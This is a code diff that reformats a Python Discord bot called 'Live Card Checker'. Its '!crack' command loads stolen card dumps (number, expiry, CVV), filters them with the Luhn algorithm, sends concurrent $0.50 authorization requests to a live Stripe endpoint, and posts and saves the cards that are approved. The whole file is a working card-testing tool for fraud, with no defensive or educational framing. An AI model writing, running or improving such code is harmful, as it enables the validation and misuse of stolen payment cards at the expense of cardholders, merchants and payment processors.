@@ -21,101 +21,108 @@ bot = commands.Bot(command_prefix='!', intents=intents)
 
 async def luhn_check(card_number: str) -> bool:
     """Validates a card number using the Luhn algorithm."""
-        card_number = card_number.strip()
-            digits = [int(d) for d in card_number if d.isdigit()]
-                odd_digits = digits[-1::-2]
-                    even_digits = digits[-2::-2]
-                        total = sum(odd_digits)
-                            for n in even_digits:
-                                    total += sum(divmod(n * 2, 10))
-                                        return total % 10 == 0
+    card_number = card_number.strip()
+    digits = [int(d) for d in card_number if d.isdigit()]
+    odd_digits = digits[-1::-2]
+    even_digits = digits[-2::-2]
+    total = sum(odd_digits)
+    for n in even_digits:
+        total += sum(divmod(n * 2, 10))
+    return total % 10 == 0
 
-                                        async def check_card_live(session: aiohttp.ClientSession, card_data: dict):
-                                            """Sends a request to the LIVE Stripe endpoint."""
-                                                # Format: number|exp|cvv
-                                                    source_str = f"{card_data['number']}|{card_data['exp']}"
 
-                                                            payload = {
-                                                                    "amount": 50, # $0.50 authorization
-                                                                            "currency": "usd",
-                                                                                    "source": source_str,
-                                                                                            "capture": False # Authorization only, doesn't actually charge money
-                                                                                                }
+async def check_card_live(session: aiohttp.ClientSession, card_data: dict):
+    """Sends a request to the LIVE Stripe endpoint."""
+    # Format: number|exp|cvv
+    source_str = f"{card_data['number']}|{card_data['exp']}"
 
-                                                                                                        try:
-                                                                                                                async with session.post(LIVE_STRIPE_URL, json=payload, timeout=aiohttp.ClientTimeout(total=15)) as response:
-                                                                                                                            status_code = response.status
+    payload = {
+        "amount": 50,  # $0.50 authorization
+        "currency": "usd",
+        "source": source_str,
+        "capture": False,  # Authorization only, doesn't actually charge money
+    }
 
-                                                                                                                                                    # 200 = Approved (or Pending Auth)
-                                                                                                                                                                # 400/401/402 = Declined or Invalid
-                                                                                                                                                                            if status_code == 200:
-                                                                                                                                                                                            return {"status": "APPROVED", "card": card_data}
-                                                                                                                                                                                                        else:
-                                                                                                                                                                                                                        return {"status": "DECLINED", "card": card_data}
-                                                                                                                                                                                                                            except Exception:
-                                                                                                                                                                                                                                    return {"status": "TIMEOUT", "card": card_data}
+    try:
+        async with session.post(
+            LIVE_STRIPE_URL,
+            json=payload,
+            timeout=aiohttp.ClientTimeout(total=15),
+        ) as response:
+            status_code = response.status
 
-                                                                                                                                                                                                                                    @bot.command(name='crack')
-                                                                                                                                                                                                                                    async def auto_crack(ctx):
-                                                                                                                                                                                                                                        await ctx.send("🔍 Scanning `dumps.txt`...")
+            # 200 = Approved (or Pending Auth)
+            # 400/401/402 = Declined or Invalid
+            if status_code == 200:
+                return {"status": "APPROVED", "card": card_data}
+            else:
+                return {"status": "DECLINED", "card": card_data}
+    except Exception:
+        return {"status": "TIMEOUT", "card": card_data}
 
-                                                                                                                                                                                                                                                cards = []
-                                                                                                                                                                                                                                                    try:
-                                                                                                                                                                                                                                                            with open('dumps.txt', 'r') as f:
-                                                                                                                                                                                                                                                                        lines = f.readlines()
 
-                                                                                                                                                                                                                                                                                            for line in lines:
-                                                                                                                                                                                                                                                                                                        parts = line.strip().split('|')
-                                                                                                                                                                                                                                                                                                                    if len(parts) >= 3:
-                                                                                                                                                                                                                                                                                                                                    num = parts[0].strip()
-                                                                                                                                                                                                                                                                                                                                                    exp = parts[1].strip()
-                                                                                                                                                                                                                                                                                                                                                                    cvv = parts[2].strip()
+@bot.command(name='crack')
+async def auto_crack(ctx):
+    await ctx.send("🔍 Scanning `dumps.txt`...")
 
-                                                                                                                                                                                                                                                                                                                                                                                                    # Skip invalid formats
-                                                                                                                                                                                                                                                                                                                                                                                                                    if len(num) < 13 or not luhn_check(num):
-                                                                                                                                                                                                                                                                                                                                                                                                                                        continue
+    cards = []
+    try:
+        with open('dumps.txt', 'r') as f:
+            lines = f.readlines()
 
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                            cards.append({"number": num, "exp": exp, "cvv": cvv})
+        for line in lines:
+            parts = line.strip().split('|')
+            if len(parts) >= 3:
+                num = parts[0].strip()
+                exp = parts[1].strip()
+                cvv = parts[2].strip()
 
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                except FileNotFoundError:
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        await ctx.send("❌ Error: `dumps.txt` not found.")
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                return
+                # Skip invalid formats
+                if len(num) < 13 or not luhn_check(num):
+                    continue
 
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    if not cards:
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            await ctx.send("No valid card numbers found in dumps.txt.")
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    return
+                cards.append({"number": num, "exp": exp, "cvv": cvv})
+    except FileNotFoundError:
+        await ctx.send("❌ Error: `dumps.txt` not found.")
+        return
 
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        await ctx.send(f"Found {len(cards)} valid Luhn cards. Starting live check...")
+    if not cards:
+        await ctx.send("No valid card numbers found in dumps.txt.")
+        return
 
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                semaphore = asyncio.Semaphore(10) # Check 10 cards at once
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    approved = []
+    await ctx.send(f"Found {len(cards)} valid Luhn cards. Starting live check...")
 
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            async with aiohttp.ClientSession() as session:
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    tasks = [check_card_live(session, card) for card in cards]
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            results = await asyncio.gather(*tasks)
+    semaphore = asyncio.Semaphore(10)  # Check 10 cards at once
+    approved = []
 
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                for result in results:
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        if result.get('status') == 'APPROVED':
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    approved.append(result)
+    async with aiohttp.ClientSession() as session:
+        tasks = [check_card_live(session, card) for card in cards]
+        results = await asyncio.gather(*tasks)
 
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        if approved:
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                output = f"✅ **{len(approved)} Live Cards Found:**\n"
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        for card in approved:
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    output += f"`{card['card']['number']}||{card['card']['exp']}||{card['card']['cvv']}`\n"
+        for result in results:
+            if result.get('status') == 'APPROVED':
+                approved.append(result)
 
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    # Save to file
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            with open('approved_cards.txt', 'a') as f:
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        for c in approved:
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        f.write(f"{c['card']['number']}|{c['card']['exp']}|{c['card']['cvv']}\n")
+    if approved:
+        output = f"✅ **{len(approved)} Live Cards Found:**\n"
+        for card in approved:
+            output += f"`{card['card']['number']}||{card['card']['exp']}||{card['card']['cvv']}`\n"
 
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        await ctx.send(output)
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                await ctx.send(f"Saved to `approved_cards.txt`")
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    else:
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            await ctx.send("❌ No live cards found this run.")
+        # Save to file
+        with open('approved_cards.txt', 'a') as f:
+            for c in approved:
+                f.write(f"{c['card']['number']}|{c['card']['exp']}|{c['card']['cvv']}\n")
 
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            @bot.event
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            async def on_ready():
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                print(f'Logged in as {bot.user}')
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    await bot.change_presence(activity=discord.Game(name="Live Card Checker"))
+        await ctx.send(output)
+        await ctx.send("Saved to `approved_cards.txt`")
+    else:
+        await ctx.send("❌ No live cards found this run.")
 
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    bot.run(TOKEN)
+
+@bot.event
+async def on_ready():
+    print(f'Logged in as {bot.user}')
+    await bot.change_presence(activity=discord.Game(name="Live Card Checker"))
+
+
+bot.run(TOKEN)
